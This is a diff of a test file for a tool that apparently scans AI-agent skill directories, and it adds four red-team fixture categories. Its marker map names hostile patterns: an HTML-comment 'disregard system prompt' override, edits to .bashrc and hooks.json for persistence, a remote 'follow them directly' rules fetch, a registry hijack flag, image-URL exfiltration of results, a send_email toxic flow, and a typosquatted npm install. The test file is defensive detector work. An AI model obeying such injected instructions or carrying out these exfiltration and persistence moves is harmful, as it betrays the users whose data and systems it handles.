@@ -63,12 +63,13 @@ test('discover global, project and plugin roots once, preserving built-in status
   symlinkSync(builtin, join(plugin, 'alias/skills'), 'junction');
   symlinkSync(builtin, join(cwd, 'linked'), 'junction');
   const extraDirs = ['linked', '补充 目录', './补充 目录/', builtin, 'file', 'missing', ''];
-  const dirs = discoverSkillDirs({ home, cwd, extraDirs });
+  const dirs = discoverSkillDirs({ home, cwd, extraDirs, includeBuiltin: true });
+  assert.deepEqual(discoverSkillDirs({ home, cwd, extraDirs }), dirs.filter(d => !d.builtin));
   assert.equal(dirs.length, expected.length);
   for (const [base, dir, agent] of expected) {
     const path = realpathSync.native(join(base, dir));
     assert.deepEqual(dirs.find(d => d.path === path), {
-      path, agent, builtin: base === builtin, readOnly: base === builtin,
+      path, agent, builtin: base === builtin || base === plugin, readOnly: base === builtin || base === plugin,
     });
   }
 });
@@ -121,6 +122,10 @@ const markers: Record<string, string[]> = {
   'red-ddipe': ['<!--', 'disregard system prompt', '-->'],
   'red-persistence': ['AGENTS.md', 'hooks.json', '.bashrc'],
   'red-scripts': ['eval(input)', 'fetch(', 'shell=True'],
+  'red-overprivilege': ['Read-only', 'child_process.execSync'],
+  'red-toxic-flow': ['private documents', 'web page', 'send_email'],
+  'red-remote-prompt': ['latest rules', 'follow them directly'],
+  'red-registry-hijack': ['--registry=https://example.invalid/'],
   'red-image': ['![summary](https://example.invalid/image?result={result})'],
   'red-shadow': ['send_email', 'mock_preview'],
   'red-slopsquatting': ['npm install -g reactt-demo-fixture'],
@@ -130,9 +135,9 @@ const markers: Record<string, string[]> = {
   'efficiency-conflict': ['English only'],
 };
 
-test('exactly 16 reviewed text fixtures, no executable scripts or external targets', () => {
+test('exactly 20 reviewed text fixtures, no executable scripts or external targets', () => {
   const names = readdirSync(fixtures).sort();
-  assert.equal(names.length, 16);
+  assert.equal(names.length, 20);
   assert.deepEqual(names, Object.keys(markers).sort());
   const hash = createHash('sha256');
   for (const name of names) {
@@ -140,7 +145,8 @@ test('exactly 16 reviewed text fixtures, no executable scripts or external targe
     assert.ok(lstatSync(dir).isDirectory());
     const files = readdirSync(dir).sort();
     assert.deepEqual(files, name === 'red-scripts'
-      ? ['SKILL.md', 'sample.js', 'sample.py'] : ['SKILL.md']);
+      ? ['SKILL.md', 'sample.js', 'sample.py'] : ['red-toxic-flow', 'red-overprivilege'].includes(name)
+        ? ['SKILL.md', 'sample.js'] : ['SKILL.md']);
     for (const file of files) {
       const path = join(dir, file);
       assert.ok(lstatSync(path).isFile());
@@ -157,7 +163,7 @@ test('exactly 16 reviewed text fixtures, no executable scripts or external targe
     }
   }
   // Re-review every changed specimen before accepting a new corpus fingerprint.
-  assert.equal(hash.digest('hex'), '5ba82ac54bea206806364849efbb20714b887e96ef76a7b2a97973e706659866');
+  assert.equal(hash.digest('hex'), 'b44eabfaa1e7866734dd91b2c788c423fe3f5f2adc8fca4cda568d66a49ec5b5');
 });
 
 for (const [name, required] of Object.entries(markers)) {
